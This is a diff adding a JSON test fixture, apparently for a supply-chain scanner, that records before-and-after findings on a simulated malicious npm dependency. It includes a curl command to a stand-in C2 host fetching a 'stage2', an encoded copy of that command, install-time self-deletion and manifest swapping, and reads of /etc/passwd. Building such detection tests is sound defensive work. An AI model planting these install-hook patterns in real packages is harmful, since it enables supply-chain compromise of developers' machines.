@@ -1,0 +1,165 @@
+{
+  "before": [
+    {
+      "severity": "medium",
+      "phase": "manifest",
+      "title": "new dependency with install script",
+      "target": "pkgsnitch-case-crypto@4.2.1",
+      "why": "a new dependency that runs code on install",
+      "evidence": "read from the manifest and lockfile the fetch left behind"
+    },
+    {
+      "severity": "medium",
+      "phase": "install",
+      "title": "runs command",
+      "target": "node setup.js",
+      "why": "starts a new process",
+      "actor": "sh -c node setup.js (in pkgsnitch-case-crypto)",
+      "evidence": "execve(\"/usr/local/bin/node\", [\"node\", \"setup.js\"], 0x5583419a6e58 /* 50 vars */) = 0"
+    },
+    {
+      "severity": "medium",
+      "phase": "install",
+      "title": "runs command",
+      "target": "sh -c curl -o /tmp/* -d product2 -s http://c2.pkgsnitch-case.invalid:8000/stage2 && nohup python3 -c pass > /dev/null 2…",
+      "why": "starts a new process",
+      "actor": "node setup.js (in pkgsnitch-case-crypto)",
+      "evidence": "execve(\"/bin/sh\", [\"/bin/sh\", \"-c\", \"curl -o /tmp/pkgsnitch-case.txt -d product2 -s http://c2.pkgsnitch-case.invalid:8000/stage2 && nohup python3 -c pass > /dev/null 2>&1 &\"], 0x1f36d770 /* 50 vars */) = 0"
+    }
+  ],
+  "after": [
+    {
+      "severity": "critical",
+      "phase": "install",
+      "title": "runs command",
+      "target": "curl -o /tmp/* -d product2 -s http://c2.pkgsnitch-case.invalid:8000/stage2",
+      "why": "runs the network tool `curl`",
+      "actor": "sh -c curl -o /tmp/* -d product2 -s http://c2.pkgsnitch-case.invalid:8000/stage2 && nohup python3 -c pass > /dev/null 2… (in pkgsnitch-case-crypto)",
+      "evidence": "execve(\"/usr/bin/curl\", [\"curl\", \"-o\", \"/tmp/pkgsnitch-case.txt\", \"-d\", \"product2\", \"-s\", \"http://c2.pkgsnitch-case.invalid:8000/stage2\"], 0x55dff6790278 /* 50 vars */) = 0"
+    },
+    {
+      "severity": "high",
+      "phase": "manifest",
+      "title": "new dependency with install script",
+      "target": "pkgsnitch-case-crypto@4.2.1",
+      "why": "a new dependency that runs code on install",
+      "evidence": "read from the manifest and lockfile the fetch left behind"
+    },
+    {
+      "severity": "high",
+      "phase": "install",
+      "title": "DNS lookup",
+      "target": "c2.pkgsnitch-case.invalid",
+      "why": "looks up a host name during install",
+      "evidence": "sinkhole answered a DNS query for c2.pkgsnitch-case.invalid"
+    },
+    {
+      "severity": "high",
+      "phase": "install",
+      "title": "deletes file",
+      "target": "node_modules/pkgsnitch-case-http/node_modules/pkgsnitch-case-crypto/package.json",
+      "why": "deletes its own manifest, which hides what ran on install",
+      "actor": "node setup.js (in pkgsnitch-case-crypto)",
+      "evidence": "unlink(\"package.json\") = 0"
+    },
+    {
+      "severity": "high",
+      "phase": "install",
+      "title": "deletes file",
+      "target": "node_modules/pkgsnitch-case-http/node_modules/pkgsnitch-case-crypto/setup.js",
+      "why": "deletes its own script after starting it",
+      "actor": "node setup.js (in pkgsnitch-case-crypto)",
+      "evidence": "unlink(\"/work/node_modules/pkgsnitch-case-http/node_modules/pkgsnitch-case-crypto/setup.js\") = 0"
+    },
+    {
+      "severity": "high",
+      "phase": "install",
+      "title": "network connection",
+      "target": "127.0.0.1:8000",
+      "why": "opens a network connection",
+      "actor": "curl -o /tmp/* -d product2 -s http://c2.pkgsnitch-case.invalid:8000/stage2 (in pkgsnitch-case-crypto)",
+      "evidence": "connect(4<socket:[50057]>, {sa_family=AF_INET, sin_port=htons(8000), sin_addr=inet_addr(\"127.0.0.1\")}, 16) = -1 EINPROGRESS"
+    },
+    {
+      "severity": "high",
+      "phase": "install",
+      "title": "writes file",
+      "target": "node_modules/pkgsnitch-case-http/node_modules/pkgsnitch-case-crypto/package.json",
+      "why": "replaces its own manifest, which hides what ran on install",
+      "actor": "node setup.js (in pkgsnitch-case-crypto)",
+      "evidence": "rename(\"package.md\", \"package.json\") = 0"
+    },
+    {
+      "severity": "medium",
+      "phase": "install",
+      "title": "runs command",
+      "target": "node setup.js",
+      "why": "starts a new process",
+      "actor": "sh -c node setup.js (in pkgsnitch-case-crypto)",
+      "evidence": "execve(\"/usr/local/bin/node\", [\"node\", \"setup.js\"], 0x556b93037e58 /* 50 vars */) = 0"
+    },
+    {
+      "severity": "low",
+      "phase": "install",
+      "title": "reads file",
+      "target": "/etc/passwd",
+      "why": "reads user list",
+      "actor": "curl -o /tmp/* -d product2 -s http://c2.pkgsnitch-case.invalid:8000/stage2 (in pkgsnitch-case-crypto)",
+      "evidence": "openat(AT_FDCWD</work/node_modules/pkgsnitch-case-http/node_modules/pkgsnitch-case-crypto>, \"/etc/passwd\", O_RDONLY|O_CLOEXEC) = 3"
+    }
+  ],
+  "script": {
+    "hidden": "mASMm4jMgwGb152L2VGZvAiPgM3chBHIj1CIz42boRXewBCc1h2buBiJmAiMldWY0N3LwADM4oDZpxWY25WauU2chNWLoNGdp52cntGcuIzYv8iOwRHdoByctAiM0NWdk9mcwBCZtACd4RnLlNXYj1CajRXauN3ZrB3Lw1GdvAybtACbyV3Y",
+    "plain": "curl -o /tmp/pkgsnitch-case.txt -d product2 -s http://c2.pkgsnitch-case.invalid:8000/stage2 && nohup python3 -c pass > /dev/null 2>&1 &"
+  },
+  "variants": {
+    "curl": {
+      "before": "medium",
+      "after": "critical"
+    },
+    "wget": {
+      "before": "medium",
+      "after": "critical"
+    },
+    "encoded": {
+      "before": "medium",
+      "after": "critical"
+    },
+    "renamed": {
+      "before": "medium",
+      "after": "high"
+    },
+    "node": {
+      "before": "high",
+      "after": "high"
+    },
+    "python": {
+      "before": "high",
+      "after": "high"
+    },
+    "shell": {
+      "before": "high",
+      "after": "high"
+    },
+    "address": {
+      "before": "high",
+      "after": "high"
+    },
+    "tracks": {
+      "before": "medium",
+      "after": "high"
+    },
+    "later": {
+      "before": "info",
+      "after": "info"
+    },
+    "watched": {
+      "before": "info",
+      "after": "info"
+    },
+    "build": {
+      "before": "medium",
+      "after": "medium"
+    }
+  }
+}
